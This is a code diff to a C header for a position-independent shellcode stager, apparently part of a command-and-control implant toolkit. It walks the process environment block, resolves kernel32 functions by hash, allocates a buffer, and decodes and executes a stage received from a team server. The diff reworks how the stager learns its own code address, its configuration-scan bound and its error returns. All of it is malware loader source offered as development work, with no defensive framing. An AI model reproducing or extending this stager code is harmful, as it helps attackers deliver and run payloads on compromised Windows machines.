@@ -67,9 +67,6 @@ typedef unsigned long long STG_PTR;               /* pointer-sized unsigned */
 #define STG_LDR_DLLBASE      0x30                 /* entry->DllBase */
 #define STG_LDR_BASENAME     0x60                 /* entry->BaseDllName.Buffer */
 #define STG_EXPDIR           136                  /* export directory in the optional header */
-/* our own address: x64 has rip-relative addressing, so this is a REL32
- * reference to ourselves and nothing absolute (see udrl/ReflectiveLoader.c) */
-#define STG_OWN(pc)          ((pc) = (STG_PTR)&stg_entry)
 #elif defined(_M_IX86)
 typedef unsigned long STG_PTR;
 #define STG_PEB()            ((STG_PTR)__readfsdword(0x30))
@@ -78,15 +75,21 @@ typedef unsigned long STG_PTR;
 #define STG_LDR_DLLBASE      0x18
 #define STG_LDR_BASENAME     0x30
 #define STG_EXPDIR           120
-/* x86 has no rip-relative addressing and &function is an absolute
- * reference the team server cannot fix; stg_entry takes its own address
- * from a return address instead (the loader's BW_REENTRY trick) */
-#define STG_OWN(pc)          ((pc) = STG_RETADDR())
-/* (and, x86 only, an absolute reference to ourselves would be one the team
- * server cannot fix: no &stg_entry there) */
 #else
 #error "stagers build for x64 or x86 only"
 #endif
+
+/* Where the code begins, the stager does not work out for itself: the
+ * prologue build.py puts in front of it hands it over as the entry's one
+ * argument (x64: lea rcx,[rip+n]; x86: call $+5 / pop / add / push). An
+ * earlier version took its own address inside stg_entry - x64 with a
+ * rip-relative reference, x86 by calling itself a second time and reading
+ * the return address, as the loader does - and scanned ahead from there.
+ * Two things were wrong with that: MSVC puts stg_entry at the very start
+ * of the code, so "ahead of stg_entry" was the whole code and the scan's
+ * bound (set when the entry sat in the middle) did not reach the head on
+ * x64; and MSVC turned the x86 re-entry into a tail jump, and the way back
+ * to the launcher after it was through a return address that was not one. */
 
 #if defined(__clang__)
 #define STG_INLINE           static __inline__ __attribute__((always_inline))
@@ -99,7 +102,9 @@ typedef unsigned long STG_PTR;
 
 /* clang's _ReturnAddress is a call to a helper (an external symbol); the
  * intrinsic is __builtin_return_address. MSVC's _ReturnAddress is the
- * intrinsic itself. */
+ * intrinsic itself. Nothing uses it now that the prologue hands over where
+ * the code begins; it stays for a protocol file that needs an address of
+ * its own. */
 #if defined(__clang__)
 #define STG_RETADDR()        ((STG_PTR)__builtin_return_address(0))
 #else
@@ -114,11 +119,13 @@ typedef unsigned long STG_PTR;
 #define STG_W4(a, b, c, d) ((unsigned long)(unsigned char)(a) | ((unsigned long)(unsigned char)(b) << 8) | \
                             ((unsigned long)(unsigned char)(c) << 16) | ((unsigned long)(unsigned char)(d) << 24))
 
-/* how far ahead of our entry the configuration head may sit. The code is at
- * most 2048 bytes (build.py's wall) and the head follows it at once, so
- * this is past anywhere the head can be - and it never reads beyond the
- * first page of the allocation, where a blob shorter than that begins */
-#define STG_SCAN             0x810
+/* how far behind the first byte of the code the configuration head may
+ * sit: more than build.py's wall (the code) and the padding to four, and
+ * still inside the blob's first page (4096 - 22), so that the scan never
+ * reads past an allocation the launcher made for the blob alone - also
+ * when there is no head and it runs to the bound. build.py checks that
+ * this is above its wall. */
+#define STG_SCAN             0x0D00
 /* the stage buffer */
 #define STG_RESERVE          0x01000000UL
 #define STG_CHUNK            0x00010000UL
@@ -148,9 +155,10 @@ typedef unsigned long STG_PTR;
 #define STG_M_RAW            1     /* another party's stage (a foreign listener): call
                                      * what was received, it carries its own decoder */
 
-/* what stg_run / the thread ends with when something went wrong. A thread
- * that ends with anything but 0 is a stager that did not get to its stage,
- * and the number says where. */
+/* what the thread ends with when something went wrong: the number comes
+ * back from stg_entry, and the prologue returns with it. A thread that ends
+ * with anything but 0 is a stager that did not get to its stage, and the
+ * number says where. */
 #define STG_E_CONFIG         0xE001 /* no configuration head behind us */
 #define STG_E_KERNEL32       0xE002 /* kernel32.dll not in the module list */
 #define STG_E_K32API         0xE003 /* a kernel32 function was not found */
@@ -168,7 +176,6 @@ typedef unsigned long STG_PTR;
 typedef unsigned long (__cdecl *STG_STAGE)(void *);
 typedef void * (__stdcall *STG_VALLOC)(void *, STG_PTR, unsigned long, unsigned long);
 typedef int   (__stdcall *STG_VFREE)(void *, STG_PTR, unsigned long);
-typedef void  (__stdcall *STG_EXIT)(unsigned long);
 typedef void * (__stdcall *STG_LOADLIBA)(const char *);
 
 /* The struct's fields, in four groups. What a seed puts in which order is
@@ -177,7 +184,7 @@ typedef void * (__stdcall *STG_LOADLIBA)(const char *);
  * into the struct carries a displacement). */
 #define STG_F_CFG   unsigned short val[2]; unsigned long num[4]; const char *str[5];
 #define STG_F_KERN  STG_PTR kern; STG_LOADLIBA LoadLibraryA;
-#define STG_F_API   STG_VALLOC VirtualAlloc; STG_VFREE VirtualFree; STG_EXIT ExitThread;
+#define STG_F_API   STG_VALLOC VirtualAlloc; STG_VFREE VirtualFree;
 #define STG_F_BUF   unsigned char * base; unsigned long fill;
 
 #include "hashes.h"           /* the seed's constants and shapes: STG_BODY, STG_S_* */
@@ -203,7 +210,10 @@ struct stg {
  * stage buffer is [0, fill) in and writable up to one chunk beyond */
 
 /* the entry: __cdecl (core.c says why) */
-unsigned long __cdecl stg_entry(void * arg);
+/* the entry: __cdecl, one argument - where the code begins (the prologue's
+ * doing, see above). Returns the thread's exit code; the stage, when it
+ * comes, never returns to it. */
+unsigned long __cdecl stg_entry(void * code);
 
 /* the protocol file's part: put the stage into s->base (s->fill bytes) and
  * hand it to stg_go */
@@ -211,7 +221,8 @@ unsigned long __cdecl stg_entry(void * arg);
      stg_run     - the protocol file's own part: puts the stage into
                    s->base (s->fill bytes) and hands it to stg_go
      stg_go      - decodes the stage and calls its first byte
-     stg_fail    - gives the buffer back and ends the thread with the number
+     stg_fail    - gives the buffer back and returns the number (so: `return
+                   stg_fail(s, STG_E_...)`)
      stg_commit  - makes the next chunk of the stage buffer writable
      stg_module, stg_export - the API lookup */
 #endif
